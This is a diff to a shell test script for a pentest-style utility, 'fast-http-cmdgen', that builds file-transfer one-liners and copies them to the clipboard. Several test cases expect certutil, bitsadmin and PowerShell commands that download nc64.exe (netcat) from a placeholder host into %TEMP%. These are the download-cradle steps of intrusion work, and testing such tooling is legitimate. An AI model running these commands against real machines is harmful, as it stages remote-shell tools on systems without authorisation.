@@ -242,8 +242,8 @@ grep -Fx 'ii: fast-http-cmdgen: required command not found: uploadserver' "${tmp
 
 # 20. No subcommand prints module usage (both directions); unknown options fail with status 2.
 ii m fast-http-cmdgen >"${tmp_dir}/t13.out"
-grep -Fx 'usage: ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic [KEYWORD]]' "${tmp_dir}/t13.out"
-grep -Fx '       ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic [KEYWORD]]' "${tmp_dir}/t13.out"
+grep -Fx 'usage: ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic|-pc [KEYWORD]]' "${tmp_dir}/t13.out"
+grep -Fx '       ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic|-pc [KEYWORD]]' "${tmp_dir}/t13.out"
 set +e
 ii m fast-http-cmdgen upload --shell cmd --bogus >"${tmp_dir}/t14.out" 2>"${tmp_dir}/t14.err"
 t14_status=$?
@@ -268,7 +268,7 @@ II_FHC_FREE_PORTS='80' II_CLIP_CMD="cat > ${tmp_dir}/c23" \
   ii m fast-http-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic certutil \
   >"${tmp_dir}/p23.out" 2>"${tmp_dir}/p23.err"
 [[ ! -s "${tmp_dir}/p23.err" ]]
-grep -Fx 'copied certutil to clipboard' "${tmp_dir}/p23.out"
+grep -Fx 'copied win/cmd/certutil to clipboard' "${tmp_dir}/p23.out"
 grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c23"
 
 # 24. --pic keyword with no match errors (status 2).
@@ -285,7 +285,23 @@ II_FHC_FREE_PORTS='80' II_TEST_SELECT='bitsadmin' II_CLIP_CMD="cat > ${tmp_dir}/
   ii m fast-http-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic \
   >"${tmp_dir}/p25.out" 2>"${tmp_dir}/p25.err"
 [[ ! -s "${tmp_dir}/p25.err" ]]
-grep -Fx 'copied bitsadmin to clipboard' "${tmp_dir}/p25.out"
+grep -Fx 'copied win/cmd/bitsadmin to clipboard' "${tmp_dir}/p25.out"
 grep -Fx "bitsadmin.exe /transfer ii-download /download /priority normal \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c25"
+
+# 26. -pc alias: single match copies directly without the TUI.
+II_FHC_FREE_PORTS='80' II_CLIP_CMD="cat > ${tmp_dir}/c26" \
+  ii m fast-http-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" -pc bitsadmin \
+  >"${tmp_dir}/p26.out" 2>"${tmp_dir}/p26.err"
+[[ ! -s "${tmp_dir}/p26.err" ]]
+grep -Fx 'copied win/cmd/bitsadmin to clipboard' "${tmp_dir}/p26.out"
+grep -Fx "bitsadmin.exe /transfer ii-download /download /priority normal \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c26"
+
+# 27. Keyword matches a path segment (powershell-iwr) and renders the wrapper cmd.
+II_FHC_FREE_PORTS='80' II_CLIP_CMD="cat > ${tmp_dir}/c27" \
+  ii m fast-http-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" -pc powershell-iwr \
+  >"${tmp_dir}/p27.out" 2>"${tmp_dir}/p27.err"
+[[ ! -s "${tmp_dir}/p27.err" ]]
+grep -Fx 'copied win/cmd/powershell-iwr to clipboard' "${tmp_dir}/p27.out"
+grep -Fx "powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:80/nc64.exe' -OutFile '%TEMP%\\nc64.exe'\"" "${tmp_dir}/c27"
 
 print 'fast-http-cmdgen contract passed'
